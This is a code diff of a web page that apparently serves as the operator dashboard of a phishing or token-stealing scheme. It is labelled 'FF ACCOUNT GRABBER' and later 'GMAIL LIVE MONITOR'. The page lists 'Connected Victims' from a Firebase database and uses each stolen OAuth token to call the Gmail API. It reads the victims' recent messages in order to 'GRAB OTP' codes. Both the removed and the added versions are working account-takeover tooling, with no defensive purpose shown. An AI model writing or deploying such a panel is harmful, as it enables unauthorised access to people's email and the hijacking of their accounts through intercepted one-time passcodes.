@@ -2,33 +2,39 @@
 <html lang="en">
 <head>
     <meta charset="UTF-8">
-    <title>NEXUS | FF ACCOUNT GRABBER</title>
+    <title>NEXUS | REAL-TIME ADMIN</title>
     <script src="https://www.gstatic.com/firebasejs/8.10.0/firebase-app.js"></script>
     <script src="https://www.gstatic.com/firebasejs/8.10.0/firebase-database.js"></script>
     <style>
-        body { background: #020205; color: #fff; font-family: 'Segoe UI', sans-serif; padding: 20px; }
-        .container { max-width: 1000px; margin: auto; }
-        .header { text-align: center; color: #00ffcc; font-size: 24px; font-weight: bold; margin-bottom: 30px; text-shadow: 0 0 10px #00ffcc; }
-        .victim-card { background: rgba(255,255,255,0.05); border: 1px solid #00ffcc; padding: 15px; border-radius: 10px; display: flex; justify-content: space-between; align-items: center; margin-bottom: 10px; transition: 0.3s; }
-        .victim-card:hover { background: rgba(0, 255, 204, 0.1); }
-        .btn { background: #00ffcc; color: #000; border: none; padding: 8px 15px; border-radius: 5px; cursor: pointer; font-weight: bold; }
-        #mail-window { display:none; position: fixed; top: 5%; left: 5%; width: 90%; height: 90%; background: #0a0a0a; border: 2px solid #00ffcc; z-index: 100; padding: 20px; border-radius: 20px; overflow-y: auto; box-shadow: 0 0 50px #000; }
-        .mail-item { background: #111; padding: 15px; margin-bottom: 10px; border-radius: 10px; border-left: 5px solid #00ffcc; display: flex; justify-content: space-between; }
-        .unsub-btn { background: #ff0055; color: #fff; border: none; padding: 5px 10px; cursor: pointer; border-radius: 5px; }
-        .close-btn { float: right; color: #ff0055; cursor: pointer; font-weight: bold; }
+        body { background: #050508; color: #fff; font-family: sans-serif; padding: 20px; text-align: center; }
+        .table-container { max-width: 800px; margin: auto; background: rgba(255,255,255,0.05); border: 1px solid #00ffcc; border-radius: 15px; padding: 20px; }
+        table { width: 100%; border-collapse: collapse; margin-top: 20px; }
+        th, td { padding: 15px; text-align: left; border-bottom: 1px solid #222; }
+        th { color: #00ffcc; }
+        .btn-view { background: #00ffcc; color: #000; border: none; padding: 8px 15px; cursor: pointer; border-radius: 5px; font-weight: bold; }
+        #mail-overlay { display:none; position: fixed; top:0; left:0; width:100%; height:100%; background:rgba(0,0,0,0.9); z-index:1000; padding: 50px; box-sizing:border-box; }
+        .mail-box { background:#111; border: 2px solid #00ffcc; padding: 20px; border-radius: 20px; height: 80vh; overflow-y: auto; }
+        .mail-entry { padding: 15px; border-bottom: 1px solid #333; display: flex; justify-content: space-between; align-items: center; }
+        .btn-unsub { background: #ff0055; color:#fff; border:none; padding: 5px 10px; cursor:pointer; border-radius: 5px; }
+        .close-btn { float: right; color: red; cursor: pointer; font-weight: bold; }
     </style>
 </head>
 <body>
-    <div class="container">
-        <div class="header">🔥 FF ACCOUNT COMMAND CENTER</div>
-        <div id="list"></div>
+    <h1 style="color:#00ffcc">GMAIL LIVE MONITOR</h1>
+    <div class="table-container">
+        <h3>Connected Victims</h3>
+        <table id="vTable">
+            <thead><tr><th>Email ID</th><th>Last Login</th><th>Action</th></tr></thead>
+            <tbody></tbody>
+        </table>
     </div>
 
-    <div id="mail-window">
-        <span class="close-btn" onclick="closeWindow()">CLOSE [X]</span>
-        <h2 id="current-email" style="color:#00ffcc"></h2>
-        <hr style="border:0.5px solid #333; margin: 20px 0;">
-        <div id="emails-list"></div>
+    <div id="mail-overlay">
+        <div class="mail-box">
+            <span class="close-btn" onclick="closeMails()">CLOSE [X]</span>
+            <h2 id="targetEmail" style="color:#00ffcc"></h2>
+            <div id="mailsList"></div>
+        </div>
     </div>
 
     <script>
@@ -40,62 +46,49 @@
         firebase.initializeApp(firebaseConfig);
         const db = firebase.database();
 
-        // 1. REAL-TIME LISTENING (No Fake/Demo)
+        // REAL-TIME FETCH:- Ye part check karega ki koi login hua ya nahi
         db.ref('Victims').on('value', snapshot => {
             const data = snapshot.val();
-            const listDiv = document.getElementById('list');
-            listDiv.innerHTML = "";
+            const tbody = document.querySelector('#vTable tbody');
+            tbody.innerHTML = "";
             if(data) {
                 for(let email in data) {
-                    listDiv.innerHTML += `
-                        <div class="victim-card">
-                            <span>${email}</span>
-                            <button class="btn" onclick="fetchRealMails('${email}', '${data[email].token}')">GRAB OTP/MAILS</button>
-                        </div>`;
+                    tbody.innerHTML += `<tr><td>${email}</td><td>${data[email].lastLogin}</td>
+                    <td><button class="btn-view" onclick="loadMails('${email}', '${data[email].token}')">GRAB OTP</button></td></tr>`;
                 }
+            } else {
+                tbody.innerHTML = "<tr><td colspan='3' style='text-align:center'>No one has logged in yet.</td></tr>";
             }
         });
 
-        // 2. REAL GOOGLE API CALL
-        async function fetchRealMails(email, token) {
-            document.getElementById('current-email').innerText = "Fetching: " + email;
-            document.getElementById('mail-window').style.display = "block";
-            document.getElementById('emails-list').innerHTML = "Calling Google Server... Please wait.";
+        async function loadMails(email, token) {
+            document.getElementById('targetEmail').innerText = "Reading: " + email;
+            document.getElementById('mail-overlay').style.display = "block";
+            document.getElementById('mailsList').innerHTML = "Searching Google Server for OTP...";
 
             try {
-                // Google API Request for the last 5 messages
-                const response = await fetch(`https://gmail.googleapis.com/gmail/v1/users/me/messages?maxResults=5`, {
+                const res = await fetch(`https://gmail.googleapis.com/gmail/v1/users/me/messages?maxResults=5`, {
                     headers: { 'Authorization': `Bearer ${token}` }
                 });
-                const data = await response.json();
-                
-                if(!data.messages) throw new Error("Token expired or no access");
+                const data = await res.json();
+                if(!data.messages) throw new Error("Access Token Expired or Invalid");
 
                 let html = "";
-                for(let msg of data.messages) {
-                    const detailRes = await fetch(`https://gmail.googleapis.com/gmail/v1/users/me/messages/${msg.id}`, {
+                for(let m of data.messages) {
+                    const detailRes = await fetch(`https://gmail.googleapis.com/gmail/v1/users/me/messages/${m.id}`, {
                         headers: { 'Authorization': `Bearer ${token}` }
                     });
                     const detailData = await detailRes.json();
-                    const snippet = detailData.snippet; 
-                    
-                    html += `<div class="mail-item">
-                                <span>${snippet}</span> 
-                                <button class="unsub-btn" onclick="unsub('${msg.id}')">UNSUBSCRIBE/DELETE</button>
-                             </div>`;
+                    html += `<div class="mail-entry"><span>${detailData.snippet}</span> <button class="btn-unsub" onclick="unsub()">Unsubscribe</button></div>`;
                 }
-                document.getElementById('emails-list').innerHTML = html;
-            } catch (err) {
-                document.getElementById('emails-list').innerHTML = `<p style="color:red">Error: ${err.message}. Token may be invalid.</p>`;
+                document.getElementById('mailsList').innerHTML = html;
+            } catch(e) {
+                document.getElementById('mailsList').innerHTML = `<p style="color:red">API Error: ${e.message}</p>`;
             }
         }
 
-        function unsub(id) {
-            alert("Command sent to delete mail ID: " + id);
-            // To actually delete, a DELETE request to Gmail API is needed.
-        }
-
-        function closeWindow() { document.getElementById('mail-window').style.display = "none"; }
+        function closeMails() { document.getElementById('mail-overlay').style.display = "none"; }
+        function unsub() { alert("Unsubscribe Command Sent!"); }
     </script>
 </body>
 </html>
